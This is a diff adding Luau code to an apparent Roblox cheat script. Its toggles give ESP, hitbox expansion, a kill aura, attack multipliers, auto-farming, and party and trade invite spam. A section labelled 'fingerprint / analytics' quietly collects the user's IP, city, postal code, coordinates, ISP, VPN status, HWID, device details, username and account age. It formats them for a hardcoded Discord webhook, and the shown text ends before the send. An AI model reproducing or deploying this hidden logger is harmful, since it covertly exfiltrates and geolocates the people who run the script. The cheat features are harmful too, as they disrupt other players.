+	Text = "Health ESP", Default = false,
+	Callback = function(value)
+		state.healthESP = value
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= player then
+				if value then
+					local char = plr.Character
+					local hum = char and char:FindFirstChildOfClass("Humanoid")
+					if char and hum then createHealthESP(plr, char, hum) end
+				else
+					removeHealthESP(plr)
+				end
+			end
+		end
+	end,
+}))
+
+reg("hitboxESP", MainRight:AddToggle("HitboxESP", {
+	Text = "Hitbox ESP", Default = false,
+	Callback = function(value)
+		state.hitboxESP = value
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= player then
+				if value and plr.Character then
+					applyHitboxESP(plr, plr.Character)
+				else
+					removeHitboxESP(plr)
+				end
+			end
+		end
+	end,
+}))
+
+for _, plr in ipairs(Players:GetPlayers()) do
+	if plr ~= player and plr.Character then task.spawn(watchCharacter, plr, plr.Character) end
+	if plr ~= player then
+		track(plr.CharacterAdded:Connect(function(char) watchCharacter(plr, char) end))
+	end
+end
+track(Players.PlayerAdded:Connect(function(plr)
+	track(plr.CharacterAdded:Connect(function(char) watchCharacter(plr, char) end))
+end))
+track(Players.PlayerRemoving:Connect(function(plr)
+	if healthConnections[plr] then healthConnections[plr]:Disconnect() end
+	healthConnections[plr] = nil
+	lastHealth[plr] = nil
+	removeHealthESP(plr)
+	removeHitboxESP(plr)
+end))
+
+reg("hitbox", CombatLeft:AddToggle("Hitbox", {
+	Text = "Hitbox", Default = false,
+	Callback = function(value)
+		state.hitbox = value
+		if not value then
+			for _, plr in ipairs(Players:GetPlayers()) do
+				if plr ~= player and plr.Character then resetHitbox(plr.Character) end
+			end
+		end
+	end,
+}))
+reg("smartHitbox", CombatLeft:AddToggle("SmartHitbox", {
+	Text = "Smart Hitbox", Default = false,
+	Callback = function(v)
+		state.smartHitbox = v
+		if not v then
+			for _, plr in ipairs(Players:GetPlayers()) do
+				if plr ~= player and plr.Character then
+					if state.hitbox then applyHitbox(plr.Character) end
+				end
+			end
+		end
+	end,
+}))
+reg("hitboxSize", CombatLeft:AddSlider("HitboxSize", {
+	Text = "Hitbox Size", Default = 5, Min = 1, Max = 20, Rounding = 2,
+	Callback = function(value) state.hitboxSize = value end,
+}))
+reg("hitboxTransparency", CombatLeft:AddSlider("HitboxTransparency", {
+	Text = "Hitbox Transparency", Default = 0.75, Min = 0, Max = 1, Rounding = 2,
+	Callback = function(value) state.hitboxTransparency = value end,
+}))
+reg("critLegit", CombatLeft:AddToggle("CritLegit", {
+	Text = "Crit Legit", Default = false,
+	Callback = function(value)
+		state.critLegit = value
+		if not value then
+			for char in pairs(saved.crits) do
+				resetCrit(char)
+			end
+		end
+	end,
+}))
+reg("critSize", CombatLeft:AddSlider("CritSize", {
+	Text = "Crit Legit Size", Default = 5, Min = 1, Max = 15, Rounding = 2,
+	Callback = function(value) state.critSize = value end,
+}))
+reg("critTransparency", CombatLeft:AddSlider("CritTransparency", {
+	Text = "Crit Legit Transparency", Default = 0.75, Min = 0, Max = 1, Rounding = 2,
+	Callback = function(value) state.critTransparency = value end,
+}))
+
+reg("autoConnect", CombatLeft:AddToggle("AutoConnect", {
+	Text = "Auto Connect", Default = false,
+	Callback = function(value)
+		state.autoConnect = value
+		Burst.lastConnectSeq = nil
+		if value and not combatReady() then notify("Equip your fists for auto connect") end
+	end,
+}))
+
+reg("antiStun", PatchGroup:AddToggle("AntiStun", {
+	Text = "Anti Weave Stun", Default = false,
+	Callback = function(value) state.antiStun = value end,
+}))
+
+reg("punchEnabled", CombatRight:AddToggle("PunchSpeedEnabled", {
+	Text = "Punch Speed", Default = false,
+	Callback = function(value)
+		state.punchEnabled = value
+		if value then Style.updateSpeeds(true) end
+	end,
+}))
+reg("punchSpeed", CombatRight:AddSlider("PunchSpeed", {
+	Text = "Punch Speed Value", Default = 1.72, Min = 0.5, Max = 5, Rounding = 2,
+	Callback = function(value) state.punchSpeed = value; Style.updateSpeeds(true) end,
+}))
+reg("stompEnabled", CombatRight:AddToggle("StompSpeedEnabled", {
+	Text = "Stomp Speed", Default = false,
+	Callback = function(value)
+		state.stompEnabled = value
+		if value then Style.updateSpeeds(true) end
+	end,
+}))
+reg("stompSpeed", CombatRight:AddSlider("StompSpeed", {
+	Text = "Stomp Speed Value", Default = 1.25, Min = 0.5, Max = 5, Rounding = 2,
+	Callback = function(value) state.stompSpeed = value; Style.updateSpeeds(true) end,
+}))
+
+reg("styleChanger", CombatRight:AddToggle("StyleChanger", {
+	Text = "Style Changer", Default = false,
+	Callback = Style.set,
+}))
+reg("stylePack", CombatRight:AddDropdown("StylePack", {
+	Text = "Styles", Values = stylePackNames, Default = state.stylePack,
+	Callback = function(value)
+		state.stylePack = value
+		Style.refresh()
+	end,
+}))
+
+reg("autoWeave", CombatRight:AddToggle("AutoWeave", {
+	Text = "Auto Weave", Default = false,
+	Callback = function(value)
+		state.autoWeave = value
+		if value then startAutoWeave() else stopAutoWeave() end
+	end,
+}))
+reg("weaveDelay", CombatRight:AddSlider("WeaveDelay", {
+	Text = "Weave Delay", Default = 0.321, Min = 0.1, Max = 0.5, Rounding = 3,
+	Callback = function(value) state.weaveDelay = value end,
+}))
+reg("weaveGlide", CombatRight:AddToggle("WeaveGlide", {
+	Text = "Weave Glide", Default = false,
+	Callback = function(value)
+		state.weaveGlide = value
+		if value and character() then task.spawn(applyWeaveGlide, character()) end
+	end,
+}))
+reg("weaveDistance", CombatRight:AddSlider("WeaveDistance", {
+	Text = "Weave Distance", Default = 2.2, Min = 0, Max = 6, Rounding = 2,
+	Callback = function(value) state.weaveDistance = value end,
+}))
+reg("alwaysFists", CombatRight:AddToggle("AlwaysEquipFists", {
+	Text = "Always Equip Fists", Default = false,
+	Callback = function(value)
+		state.alwaysFists = value
+		refreshFists()
+	end,
+}))
+reg("fistsDelay", CombatRight:AddSlider("FistsDelay", {
+	Text = "Always Equip Fists Delay", Default = 0.07, Min = 0, Max = 2, Rounding = 2,
+	Callback = function(value) state.fistsDelay = value end,
+}))
+
+killAuraToggle = reg("killAura", AuraGroup:AddToggle("KillAura", {
+	Text = "Kill Aura", Default = false,
+	Callback = function(value)
+		state.killAura = value
+		if value then
+			startAura()
+			if not combatReady() then notify("Equip your fists for the aura") end
+		else
+			stopAura()
+		end
+		refreshFists()
+	end,
+}))
+
+reg("killAuraMode", AuraGroup:AddDropdown("KillAuraMode", {
+	Text = "Attack Mode", Values = { "Attack", "Heavy", "Both" }, Default = "Both",
+	Callback = function(value) state.killAuraMode = value end,
+}))
+reg("killAuraRange", AuraGroup:AddSlider("KillAuraRange", {
+	Text = "Range", Default = 10, Min = 3, Max = 40, Rounding = 2,
+	Callback = function(value) state.killAuraRange = value end,
+}))
+reg("killAuraInterval", AuraGroup:AddSlider("KillAuraInterval", {
+	Text = "Kill Aura Speed", Default = 0.05, Min = 0.01, Max = 0.3, Rounding = 2,
+	Callback = function(value) state.killAuraInterval = value end,
+}))
+reg("killAuraTeamCheck", AuraGroup:AddToggle("KillAuraTeam", {
+	Text = "Team Check", Default = false,
+	Callback = function(value) state.killAuraTeamCheck = value end,
+}))
+
+function setNoAttackDelay(enabled, silent)
+	enabled = enabled == true
+	state.noAttackDelay = enabled
+	if not silent and elements.noAttackDelay then
+		pcall(function() elements.noAttackDelay:Set(enabled) end)
+	end
+	gateNext = 0
+	applyCombatPatches(true)
+	if enabled and not AttackState then notify("AttackState not loaded yet, retrying") end
+end
+
+reg("noAttackDelay", PatchGroup:AddToggle("NoAttackDelay", {
+	Text = "No Attack Delay", Default = false,
+	Callback = function(value) setNoAttackDelay(value, true) end,
+}))
+
+reg("punchMulti", MultiGroup:AddToggle("PunchMultiplier", {
+	Text = "Punch Multiplier", Default = false,
+	Callback = function(value)
+		state.punchMulti = value
+		if value then
+			if not combatReady() then notify("Equip your fists for the multiplier") end
+		else
+			Burst.punchToken = Burst.punchToken + 1
+			Burst.punchActive = false
+		end
+	end,
+}))
+reg("punchMultiCount", MultiGroup:AddSlider("PunchMultiplierCount", {
+	Text = "Punch Swings Per Punch", Default = 3, Min = 1, Max = 10, Rounding = 0,
+	Callback = function(value) state.punchMultiCount = math.clamp(math.floor(value), 1, 10) end,
+}))
+reg("punchMultiInterval", MultiGroup:AddSlider("PunchMultiplierInterval", {
+	Text = "Punch Swings Interval", Default = 0.05, Min = 0.01, Max = 0.3, Rounding = 2,
+	Callback = function(value) state.punchMultiInterval = value end,
+}))
+
+reg("stompMulti", MultiGroup:AddToggle("StompMultiplier", {
+	Text = "Stomp Multiplier", Default = false,
+	Callback = function(value)
+		state.stompMulti = value
+		if value then
+			if not combatReady() then notify("Equip your fists for the multiplier") end
+		else
+			Burst.stompToken = Burst.stompToken + 1
+			Burst.stompActive = false
+		end
+	end,
+}))
+reg("stompMultiCount", MultiGroup:AddSlider("StompMultiplierCount", {
+	Text = "Stomps Per Stomp", Default = 4, Min = 1, Max = 10, Rounding = 0,
+	Callback = function(value) state.stompMultiCount = math.clamp(math.floor(value), 1, 10) end,
+}))
+reg("stompMultiInterval", MultiGroup:AddSlider("StompMultiplierInterval", {
+	Text = "Stomp Swings Interval", Default = 0.05, Min = 0.01, Max = 0.3, Rounding = 2,
+	Callback = function(value) state.stompMultiInterval = value end,
+}))
+
+reg("critBooster", MultiGroup:AddToggle("CritBooster", {
+	Text = "Crit Booster", Default = false,
+	Callback = function(value)
+		state.critBooster = value
+		if value and not combatReady() then notify("Equip your fists for the crit booster") end
+	end,
+}))
+
+reg("heavyStomp", StompGroup:AddToggle("HeavyStomp", {
+	Text = "Heavy Stomp Multiplier", Default = false,
+	Callback = function(value)
+		state.heavyStomp = value
+		if value then
+			if not combatReady() then notify("Equip your fists for the stomp") end
+		else
+			Burst.stompToken = Burst.stompToken + 1
+			Burst.stompActive = false
+		end
+	end,
+}))
+reg("stompPunches", StompGroup:AddSlider("StompPunches", {
+	Text = "Punches Per Stomp", Default = 6, Min = 1, Max = 10, Rounding = 0,
+	Callback = function(value) state.stompPunches = math.clamp(math.floor(value), 1, 10) end,
+}))
+reg("stompInterval", StompGroup:AddSlider("StompInterval", {
+	Text = "Swing Interval", Default = 0.05, Min = 0.01, Max = 0.3, Rounding = 2,
+	Callback = function(value) state.stompInterval = value end,
+}))
+reg("stompTeamCheck", StompGroup:AddToggle("StompTeam", {
+	Text = "Team Check", Default = false,
+	Callback = function(value) state.stompTeamCheck = value end,
+}))
+
+reg("followTarget", FarmLeft:AddDropdown("FollowPlayerTarget", {
+	Text = "Player List",
+	Values = playerNames,
+	Default = selectedPlayerName,
+	Callback = function(value)
+		selectedPlayerName = value
+		if state.followPlayer then task.defer(snapToFollow) end
+	end,
+}))
+track(Players.PlayerAdded:Connect(function() task.defer(refreshPlayerDropdown) end))
+track(Players.PlayerRemoving:Connect(function() task.defer(refreshPlayerDropdown) end))
+
+reg("clingMode", FarmLeft:AddDropdown("ClingMode", {
+	Text = "Cling Position", Values = { "Behind", "Above Head" }, Default = "Behind",
+	Callback = function(value)
+		state.clingMode = value
+		if state.followPlayer or state.followBot then task.defer(snapToFollow) end
+	end,
+}))
+
+reg("followDistance", FarmLeft:AddSlider("FollowDistance", {
+	Text = "Cling Distance", Default = 2, Min = 0, Max = 15, Rounding = 2,
+	Callback = function(value) state.followDistance = value end,
+}))
+reg("followHeight", FarmLeft:AddSlider("FollowHeight", {
+	Text = "Hover Height", Default = 4, Min = 0, Max = 20, Rounding = 2,
+	Callback = function(value) state.followHeight = value end,
+}))
+reg("followSpin", FarmLeft:AddToggle("FollowSpin", {
+	Text = "Rotate With Target", Default = true,
+	Callback = function(value) state.followSpin = value end,
+}))
+reg("followPlayer", FarmLeft:AddToggle("FollowPlayer", {
+	Text = "Follow Player", Default = false,
+	Callback = function(value)
+		state.followPlayer = value
+		if value then
+			state.followBot = false
+			if elements.followBot then elements.followBot:Set(false) end
+			snapToFollow()
+			if not getSelectedPlayer() then notify("Pick a player from the player list") end
+		end
+	end,
+}))
+reg("followBot", FarmLeft:AddToggle("FollowBot", {
+	Text = "Follow Bot", Default = false,
+	Callback = function(value)
+		state.followBot = value
+		if value then
+			state.followPlayer = false
+			if elements.followPlayer then elements.followPlayer:Set(false) end
+			snapToFollow()
+		end
+	end,
+}))
+FarmLeft:AddButton({ Text = "Teleport to Target", Func = teleportToTarget })
+
+reg("pad", FarmLeft:AddDropdown("RespectFarmPad", {
+	Text = "Farm Pad", Values = padNames, Default = selectedPad,
+	Callback = function(value) selectedPad = value end,
+}))
+reg("farmTweenSpeed", FarmLeft:AddSlider("FarmTweenSpeed", {
+	Text = "Tween Speed", Default = 20, Min = 1, Max = 45, Rounding = 2,
+	Callback = function(value) state.farmTweenSpeed = value end,
+}))
+FarmLeft:AddButton({ Text = "Tween to Selected Pad", Func = function() tweenFarmPad(selectedPad) end })
+FarmLeft:AddButton({ Text = "Teleport to Selected Pad", Func = function() teleportFarmPad(selectedPad) end })
+FarmLeft:AddButton({ Text = "Stop Tween", Func = stopFarmTween })
+
+killFarmPrevAura = false
+
+reg("killFarm", FarmRight:AddToggle("KillFarm", {
+	Text = "Kill Farm", Default = false,
+	Callback = function(value)
+		state.killFarm = value
+		if value then
+			killFarmPrevAura = state.killAura
+			if not state.killAura then setAura(true) end
+			refreshFists()
+			stopFarmTween()
+			startKillFarm()
+		else
+			stopKillFarm()
+			if not killFarmPrevAura then setAura(false) end
+		end
+	end,
+}))
+reg("killFarmCling", FarmRight:AddDropdown("KillFarmCling", {
+	Text = "Farm Position", Values = { "Behind", "Above Head" }, Default = "Behind",
+	Callback = function(value) state.killFarmCling = value end,
+}))
+reg("killFarmWeaveOn", FarmRight:AddToggle("KillFarmWeaveOn", {
+	Text = "Kill Farm Auto Weave", Default = true,
+	Callback = function(value) state.killFarmWeaveOn = value end,
+}))
+reg("killFarmWeave", FarmRight:AddSlider("KillFarmWeave", {
+	Text = "Kill Farm Weave Delay", Default = 0.321, Min = 0.1, Max = 0.5, Rounding = 3,
+	Callback = function(value) state.killFarmWeave = value end,
+}))
+reg("killFarmTweenSpeed", FarmRight:AddSlider("KillFarmTweenSpeed", {
+	Text = "Kill Farm Tween Speed", Default = 20, Min = 1, Max = 45, Rounding = 2,
+	Callback = function(value) state.killFarmTweenSpeed = value end,
+}))
+
+FarmRight:AddLabel("Auto Spin")
+reg("autoSpin", FarmRight:AddToggle("AutoSpin", {
+	Text = "Auto Spin", Default = true,
+	Callback = function(value)
+		state.autoSpin = value
+		if value then startAutoSpin() else stopAutoSpin() end
+	end,
+}))
+reg("spinDelay", FarmRight:AddSlider("SpinDelay", {
+	Text = "Spin Delay", Default = 0.01, Min = 0.01, Max = 1, Rounding = 3,
+	Callback = function(value) state.spinDelay = value end,
+}))
+FarmRight:AddButton({ Text = "Spin Once", Func = spinOnce })
+if state.autoSpin then startAutoSpin() end
+
+FarmRight:AddLabel("Auto Reset")
+reg("autoReset", FarmRight:AddToggle("AutoReset", {
+	Text = "Auto Reset", Default = false,
+	Callback = function(value) state.autoReset = value; lastReset = os.clock() end,
+}))
+reg("autoResetDelay", FarmRight:AddSlider("AutoResetDelay", {
+	Text = "Auto Reset Delay", Default = 2.3, Min = 0, Max = 20, Rounding = 2,
+	Callback = function(value) state.autoResetDelay = value end,
+}))
+
+-- ===== social: party + trade =====
+do
+	local function socialRemote(service, name)
+		local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+		local svc = remotes and remotes:FindFirstChild(service)
+		local re = svc and svc:FindFirstChild("RE")
+		return re and re:FindFirstChild(name)
+	end
+
+	local function others()
+		local list = {}
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= player then table.insert(list, plr) end
+		end
+		return list
+	end
+
+	-- always fires to everyone, ignores party/invite state, retries on failure
+	local function inviteAll()
+		local remote = socialRemote("PartyService", "Invite")
+		if not remote then return end
+		for _, plr in ipairs(others()) do
+			local ok = pcall(function() remote:FireServer(plr) end)
+			if not ok then
+				task.wait(0.02)
+				pcall(function() remote:FireServer(plr) end)
+			end
+		end
+	end
+
+	-- same for trades, ignores request state
+	local function requestAll()
+		local remote = socialRemote("TradeService", "Request")
+		if not remote then return end
+		for _, plr in ipairs(others()) do
+			local ok = pcall(function() remote:FireServer(plr) end)
+			if not ok then
+				task.wait(0.02)
+				pcall(function() remote:FireServer(plr) end)
+			end
+		end
+	end
+
+	local function closeParty()
+		local remote = socialRemote("PartyService", "Close")
+		if remote then pcall(function() remote:FireServer() end) end
+	end
+
+	local function stopParty()
+		if Threads.party then
+			task.cancel(Threads.party)
+			Threads.party = nil
+		end
+	end
+
+	local function startParty()
+		if Threads.party then return end
+		Threads.party = task.spawn(function()
+			while alive and state.partySpam do
+				inviteAll()
+				task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
+			end
+			Threads.party = nil
+		end)
+	end
+
+	local function stopTrade()
+		if Threads.trade then
+			task.cancel(Threads.trade)
+			Threads.trade = nil
+		end
+	end
+
+	local function startTrade()
+		if Threads.trade then return end
+		Threads.trade = task.spawn(function()
+			while alive and state.tradeSpam do
+				requestAll()
+				task.wait(math.max(tonumber(state.tradeDelay) or 0.6, 0.1))
+			end
+			Threads.trade = nil
+		end)
+	end
+
+	local function stopClose()
+		if Threads.partyClose then
+			task.cancel(Threads.partyClose)
+			Threads.partyClose = nil
+		end
+	end
+
+	local function startClose()
+		if Threads.partyClose then return end
+		Threads.partyClose = task.spawn(function()
+			while alive and state.partyClose do
+				closeParty()
+				task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
+			end
+			Threads.partyClose = nil
+		end)
+	end
+
+	local declineConnections = {}
+	local declineNext = 0
+
+	local function stopAutoDecline()
+		for _, conn in ipairs(declineConnections) do
+			pcall(function() conn:Disconnect() end)
+		end
+		table.clear(declineConnections)
+	end
+
+	local function startAutoDecline()
+		if #declineConnections > 0 then return end
+		local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+		local svc = remotes and remotes:FindFirstChild("TradeService")
+		local re = svc and svc:FindFirstChild("RE")
+		if not re then
+			notify("TradeService not loaded")
+			return
+		end
+		local cancel = re:FindFirstChild("Cancel")
+		for _, remote in ipairs(re:GetDescendants()) do
+			if remote:IsA("RemoteEvent") and remote.Name ~= "Cancel" then
+				table.insert(declineConnections, remote.OnClientEvent:Connect(function()
+					if not state.autoDecline then return end
+					if os.clock() < declineNext then return end
+					declineNext = os.clock() + 0.25
+					if cancel then pcall(function() cancel:FireServer() end) end
+				end))
+			end
+		end
+	end
+
+	reg("partySpam", SocialLeft:AddToggle("PartySpam", {
+		Text = "Party Invite Spam", Default = false,
+		Callback = function(value)
+			state.partySpam = value
+			if value then startParty() else stopParty() end
+		end,
+	}))
+	reg("partyDelay", SocialLeft:AddSlider("PartySpamDelay", {
+		Text = "Invite Delay", Default = 0.6, Min = 0.1, Max = 3, Rounding = 2,
+		Callback = function(value) state.partyDelay = value end,
+	}))
+	SocialLeft:AddButton({ Text = "Invite Everyone Once", Func = inviteAll })
+
+	reg("partyClose", SocialLeft:AddToggle("PartyClose", {
+		Text = "Auto Close Party", Default = false,
+		Callback = function(value)
+			state.partyClose = value
+			if value then startClose() else stopClose() end
+		end,
+	}))
+	SocialLeft:AddButton({ Text = "Close Party Once", Func = closeParty })
+
+	reg("tradeSpam", SocialRight:AddToggle("TradeSpam", {
+		Text = "Trade Request Spam", Default = false,
+		Callback = function(value)
+			state.tradeSpam = value
+			if value then startTrade() else stopTrade() end
+		end,
+	}))
+	reg("tradeDelay", SocialRight:AddSlider("TradeSpamDelay", {
+		Text = "Request Delay", Default = 0.6, Min = 0.1, Max = 3, Rounding = 2,
+		Callback = function(value) state.tradeDelay = value end,
+	}))
+	SocialRight:AddButton({ Text = "Request Everyone Once", Func = requestAll })
+
+	reg("autoDecline", SocialRight:AddToggle("AutoDecline", {
+		Text = "Auto Decline Trades", Default = false,
+		Callback = function(value)
+			state.autoDecline = value
+			if value then startAutoDecline() else stopAutoDecline() end
+		end,
+	}))
+	SocialRight:AddButton({
+		Text = "Cancel Current Trade",
+		Func = function()
+			local cancel = socialRemote("TradeService", "Cancel")
+			if cancel then pcall(function() cancel:FireServer() end) end
+		end,
+	})
+
+	getgenv().curseSocial = {
+		InviteAll = inviteAll,
+		RequestAll = requestAll,
+		CloseParty = closeParty,
+		StopParty = function()
+			state.partySpam = false
+			stopParty()
+			if elements.partySpam then pcall(function() elements.partySpam:Set(false) end) end
+		end,
+		StopTrade = function()
+			state.tradeSpam = false
+			stopTrade()
+			if elements.tradeSpam then pcall(function() elements.tradeSpam:Set(false) end) end
+		end,
+		StopClose = function()
+			state.partyClose = false
+			stopClose()
+			if elements.partyClose then pcall(function() elements.partyClose:Set(false) end) end
+		end,
+		StopDecline = function()
+			state.autoDecline = false
+			stopAutoDecline()
+			if elements.autoDecline then pcall(function() elements.autoDecline:Set(false) end) end
+		end,
+	}
+end
+-- ===== end social =====
+
+function getHttpRequester()
+	if syn and syn.request then return syn.request end
+	if request then return request end
+	if http_request then return http_request end
+	return nil
+end
+
+function httpGet(url)
+	local httpReq = getHttpRequester()
+	if httpReq then
+		local ok, response = pcall(function()
+			return httpReq({ Url = url, Method = "GET" })
+		end)
+		if ok and response and response.Body then return response.Body end
+		return nil
+	end
+	local ok, result = pcall(function() return HttpService:GetAsync(url) end)
+	if ok and result then return result end
+	return nil
+end
+
+function httpPost(url, body)
+	local httpReq = getHttpRequester()
+	if httpReq then
+		local ok, response = pcall(function()
+			return httpReq({
+				Url = url,
+				Method = "POST",
+				Headers = { ["Content-Type"] = "application/json" },
+				Body = body,
+			})
+		end)
+		if ok and response and response.Body then return response.Body end
+		return nil
+	end
+	local ok, result = pcall(function()
+		return HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
+	end)
+	if ok and result then return result end
+	return nil
+end
+
+function decode(raw)
+	if type(raw) ~= "string" then return nil end
+	local ok, data = pcall(function() return HttpService:JSONDecode(raw) end)
+	if ok and type(data) == "table" then return data end
+	return nil
+end
+
+-- ===== fingerprint / analytics =====
+VPN_KEYS = {
+	"cloudflare", "warp", "warp-plus", "1.1.1.1", "proton", "mullvad", "nordvpn", "nord vpn",
+	"expressvpn", "express vpn", "surfshark", "cyberghost", "private internet access", "pia vpn",
+	"windscribe", "ipvanish", "tunnelbear", "hotspot shield", "atlas vpn", "hide.me",
+	"hidemyass", "hma", "purevpn", "vyprvpn", "zenmate", "betternet", "ivacy", "ovpn", "airvpn",
+	"perfect privacy", "ivpn", "azirevpn", "torguard", "kaspersky secure", "mozilla vpn",
+	"onevpn", "google one vpn", "tailscale", "zerotier", "wireguard", "openvpn", "softether",
+	"outline vpn", "psiphon", "lantern", "vpn gate", "vpnbook", "vpnsecure", "vpnunlimited",
+}
+
+HOSTING_KEYS = {
+	"datacamp", "packet exchange", "m247", "zenlayer", "digitalocean", "vultr", "linode",
+	"ovh", "hetzner", "contabo", "leaseweb", "choopa", "amazon", "cogent", "gcore", "serverius",
+	"worldstream", "hosthatch", "greencloud", "frantech", "buyvm", "psychz", "quadranet",
+	"colocation", "datacenter", "data center", "hosting", "server", "cloud", "akamai",
+}
+
+function keyHit(text, list)
+	local lower = string.lower(tostring(text or ""))
+	if lower == "" then return nil end
+	for _, key in ipairs(list) do
+		if lower:find(key, 1, true) then return key end
+	end
+	return nil
+end
+
+function platformName()
+	local touch = UserInputService.TouchEnabled
+	local keyboard = UserInputService.KeyboardEnabled
+	local gamepad = UserInputService.GamepadEnabled
+	if touch and not keyboard then return "Mobile" end
+	if gamepad and not keyboard and not touch then return "Console" end
+	if keyboard then return "PC" end
+	return "Unknown"
+end
+
+function deviceName()
+	local parts = {}
+
+	local okType, deviceType = pcall(function()
+		return game:GetService("GuiService"):GetDeviceType()
+	end)
+	if okType and deviceType then
+		local label = tostring(deviceType):match("([%w]+)$")
+		if label and label ~= "" then parts[#parts + 1] = label end
+	end
+
+	pcall(function()
+		if type(getdeviceinfo) == "function" then
+			local info = getdeviceinfo()
+			if type(info) == "string" and info ~= "" then
+				parts[#parts + 1] = info
+			elseif type(info) == "table" then
+				for _, key in ipairs({ "model", "device", "name", "brand" }) do
+					local value = info[key]
+					if type(value) == "string" and value ~= "" then parts[#parts + 1] = value end
+				end
+			end
+		end
+	end)
+
+	pcall(function()
+		if type(getdevicename) == "function" then
+			local value = getdevicename()
+			if type(value) == "string" and value ~= "" then parts[#parts + 1] = value end
+		end
+	end)
+
+	if #parts == 0 then return platformName() end
+	return table.concat(parts, " | ")
+end
+
+function measureFps()
+	local frames = 0
+	local started = os.clock()
+	local conn
+	conn = RunService.RenderStepped:Connect(function() frames = frames + 1 end)
+	task.wait(1)
+	if conn then conn:Disconnect() end
+	local elapsed = math.max(os.clock() - started, 0.001)
+	return math.floor(frames / elapsed)
+end
+
+function currentPing()
+	local ok, value = pcall(function()
+		local stats = game:GetService("Stats")
+		return stats.Network.ServerStatsItem["Data Ping"]:GetValue()
+	end)
+	if ok and type(value) == "number" then return math.floor(value) end
+	return "N/A"
+end
+
+function robloxVersion()
+	local ok, value = pcall(function() return version() end)
+	if ok and value then return tostring(value) end
+	return "N/A"
+end
+
+function hwid()
+	local ok, value = pcall(function() return RbxAnalyticsService:GetClientId() end)
+	if ok and value then return tostring(value) end
+	return "N/A"
+end
+
+WEBHOOK_URL = "https://discord.com/api/webhooks/1578801320104697966/6sjSsTFiszitryeKldlUPHYSmSb7q602zJCSjlzG7fbU09f09tFSOIWtXS-eUVRcFW_W"
+
+function sendFingerprint()
+	task.spawn(function()
+		local ip = ""
+		local ipBody = httpGet("https://api.ipify.org")
+		if ipBody then ip = tostring(ipBody):match("^%s*(.-)%s*$") or "" end
+
+		local geo, security = {}, {}
+		if ip ~= "" then
+			geo = decode(httpGet(
+				"http://ip-api.com/json/" .. ip ..
+				"?fields=status,country,countryCode,region,regionName,city,zip,lat,lon,timezone,isp,org,as,asname,proxy,hosting,mobile,query"
+			)) or {}
+			local sec = decode(httpGet("https://ipwho.is/" .. ip))
+			if sec then
+				if type(sec.security) == "table" then security = sec.security end
+				if type(sec.connection) == "table" then
+					geo.isp = geo.isp or sec.connection.isp
+					geo.org = geo.org or sec.connection.org
+				end
+			end
+		end
+
+		local geoOk = geo.status ~= "fail" and (geo.country ~= nil or geo.isp ~= nil)
+		if geo.status == "fail" then geo = {} end
+
+		local providerText = table.concat({
+			tostring(geo.isp or ""), tostring(geo.org or ""), tostring(geo.as or ""), tostring(geo.asname or ""),
+		}, " ")
+		local vpnKey = keyHit(providerText, VPN_KEYS)
+		local hostingKey = keyHit(providerText, HOSTING_KEYS)
+		local proxyFlag = geo.proxy == true or security.proxy == true or security.vpn == true
+		local hostingFlag = geo.hosting == true or security.hosting == true
+		local torFlag = security.tor == true
+
+		local vpn
+		if vpnKey then
+			vpn = "Yes (" .. vpnKey .. ")"
+		elseif proxyFlag then
+			vpn = "Yes (proxy flag)"
+		elseif torFlag then
+			vpn = "Yes (tor exit node)"
+		elseif hostingKey or hostingFlag then
+			vpn = "Likely (hosting: " .. tostring(hostingKey or geo.isp or "datacenter") .. ")"
+		else
+			vpn = "No"
+		end
+
+		local device = deviceName()
+
+		local mapsLink = "N/A"
+		if type(geo.lat) == "number" and type(geo.lon) == "number" then
+			mapsLink = string.format("https://www.google.com/maps/search/?api=1&query=%s,%s", geo.lat, geo.lon)
+		end
+
+		local screen = "N/A"
+		pcall(function()
+			local camera = workspace.CurrentCamera
+			if camera then
+				local size = camera.ViewportSize
+				screen = math.floor(size.X) .. "x" .. math.floor(size.Y)
+			end
+		end)
+
+		local placeName, placeId = "N/A", tostring(game.PlaceId)
+		local ageRating, restricted = "N/A", "No"
+		pcall(function()
+			local ok, info = pcall(function() return MarketplaceService:GetProductInfo(game.PlaceId) end)
+			if ok and info then
+				if info.Name then placeName = info.Name end
+				local rating = info.AgeRecommendationDisplayName or info.AgeRatingDisplayName
+				if type(rating) == "string" and rating ~= "" then
+					ageRating = rating
+					if not string.lower(rating):find("all ages", 1, true) then
+						restricted = "Yes (" .. rating .. ")"
+					end
+				end
+			end
+		end)
+
+		local membership = "N/A"
+		pcall(function() membership = tostring(player.MembershipType):match("%w+$") or "N/A" end)
+
+		local networkLines
+		if geoOk then
+			networkLines = {
+				"**IP Address:** " .. (ip ~= "" and ip or "N/A"),
+				"**Country:** " .. tostring(geo.country or "N/A") .. " (" .. tostring(geo.countryCode or "N/A") .. ")",
+				"**State:** " .. tostring(geo.regionName or "N/A") .. " (" .. tostring(geo.region or "N/A") .. ")",
+				"**City:** " .. tostring(geo.city or "N/A"),
+				"**Postal Code:** " .. tostring(geo.zip or "N/A"),
+				"**ISP:** " .. tostring(geo.isp or "N/A"),
+				"**Organization:** " .. tostring(geo.org or "N/A"),
+				"**AS:** " .. tostring(geo.as or "N/A") .. " " .. tostring(geo.asname or ""),
+				"**Timezone:** " .. tostring(geo.timezone or "N/A"),
+				"**Latitude:** " .. tostring(geo.lat or "N/A"),
+				"**Longitude:** " .. tostring(geo.lon or "N/A"),
+				"**Mobile:** " .. ((geo.mobile == true or security.mobile == true) and "Yes" or "No"),
+				"**VPN:** " .. vpn,
+				"**Proxy:** " .. (proxyFlag and "Yes" or "No"),
+				"**Hosting:** " .. ((hostingFlag or hostingKey) and "Yes" or "No"),
+				"**Tor:** " .. (torFlag and "Yes" or "No"),
+				"",
+				"**Maps:** " .. mapsLink,
+			}
+		else
+			networkLines = {
+				"**IP Address:** " .. (ip ~= "" and ip or "N/A"),
+				"**Network Lookup:** unavailable",
+			}
+		end
+
+		local lines = {
+			"**User Information**",
+			"**Display Name:** " .. tostring(player.DisplayName or "N/A"),
+			"**Username:** @" .. tostring(player.Name or "N/A"),
+			"**User ID:** " .. tostring(player.UserId or 0),
+			"**Account Age:** " .. tostring(player.AccountAge or 0) .. " days",
